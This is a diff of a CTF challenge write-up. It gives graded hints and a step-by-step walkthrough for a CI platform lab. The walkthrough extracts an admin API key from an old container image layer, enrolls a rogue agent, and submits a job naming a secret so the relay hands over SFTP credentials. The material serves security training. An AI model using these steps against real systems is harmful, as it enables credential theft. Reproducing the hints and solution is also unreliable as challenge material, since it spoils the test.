@@ -10,13 +10,13 @@
 These are the challenge's hints from CTFd, smallest first. Open one, try again, and only then open the next: everything after this section gives the solution away.
 
 ??? tip "Hint 1 (30 points in CTFd)"
-    Who decides which secrets an agent gets?
+    An agent fetches a job's secrets from the relay with `GET /relay/v1/jobs/<id>/secrets` (`services/api/app/routes/agents.py`). Read which secrets that route hands out, and who decides that.
 
 ??? tip "Hint 2 (75 points in CTFd)"
-    Read the jobs route and how an agent fetches secrets.
+    The relay hands out every connection the job's spec names in `secretRefs`, and whoever submits the job writes the spec. With the Admin key from One Registry you can make a pool in HR, enroll an agent in it and submit jobs to it.
 
 ??? tip "Hint 3 (150 points in CTFd)"
-    Create your own pool and agent.
+    With the Admin key make a pool (`POST /api/v1/compute/pools`) and an enrollment token for it, run `agentctl enroll` with that token, submit a job to your pool whose `secretRefs` names `hr-sftp`, then `agentctl lease` and `agentctl secrets` it.
 
 <dl class="finding">
 <dt>Finding</dt><dd>F2</dd>
@@ -69,6 +69,8 @@ runs the agent that will receive them.
 
 ## Normal behaviour
 
+### Take the Admin key
+
 Take the Admin key from the old `cell/api:1.8` image, as in [One Registry](08-one-registry.md):
 
 ```bash
@@ -79,7 +81,14 @@ OCI='Accept: application/vnd.oci.image.manifest.v1+json, application/vnd.docker.
 LAYER=$(curl -s -u "$AUTH" -H "$OCI" "$REGISTRY/v2/cell/api/manifests/1.8" | jq -r '.layers[3].digest')
 ADMIN=$(curl -s -u "$AUTH" "$REGISTRY/v2/cell/api/blobs/$LAYER" | tar -xzOf - app/seed/hoppa.env \
   | sed -n 's/^ADMIN_API_KEY=//p')
+echo "Admin key: ${ADMIN:0:6}..."
 ```
+
+```text
+Admin key: pk_8d1...
+```
+
+### See what an Admin may read
 
 The Admin key reads HR's connections. Secrets show up only as `has_secret`:
 
@@ -93,6 +102,8 @@ curl -s "$PIPELYN/api/v1/workspaces/hr/connections" -H "Authorization: Bearer $A
 {"name":"hr-sftp","type":"sftp","has_secret":true}
 ```
 
+### Ask the relay without an agent
+
 The relay only talks to enrolled agents that sign their requests:
 
 ```bash
@@ -105,7 +116,9 @@ curl -s http://pipelyn.localhost:8443/relay/v1/jobs; echo
 
 ## Exploit
 
-Create a pool in HR and a one-time enrollment token for it. The random suffix lets you run this
+### Make a pool and an enrollment token
+
+An Admin may make compute pools. Create one in HR and a one-time enrollment token for it. The random suffix lets you run this
 again:
 
 ```bash
@@ -119,6 +132,8 @@ TOKEN=$(curl -s -X POST "$PIPELYN/api/v1/compute/pools/$POOL/enrollment-tokens" 
 ```text
 {"name":"mila-laptop-7472","workspace":"hr","enrollment":"open"}
 ```
+
+### Enroll your own agent
 
 Enroll your own agent with `agentctl`. It generates the agent's key and keeps it in the `agentctl`
 volume:
@@ -138,7 +153,9 @@ HTTP 201 POST /relay/v1/agents/enroll
 
 (`agentctl` enrolls once. To start over, remove its volume: `docker volume rm pipelyn_agentctl`.)
 
-Submit a job to your pool whose spec names the secret you want:
+### Submit a job that names the secret
+
+Submit a job to your pool whose spec names the secret you want in `secretRefs`:
 
 ```bash
 JOB=$(curl -s "$PIPELYN/api/v1/compute/jobs" -H "Authorization: Bearer $ADMIN" -H 'Content-Type: application/json' \
@@ -150,6 +167,8 @@ echo "$JOB"
 ```text
 job_75617a100791
 ```
+
+### Lease the job and ask for its secrets
 
 Lease it with your agent, then ask the relay for the job's secrets:
 
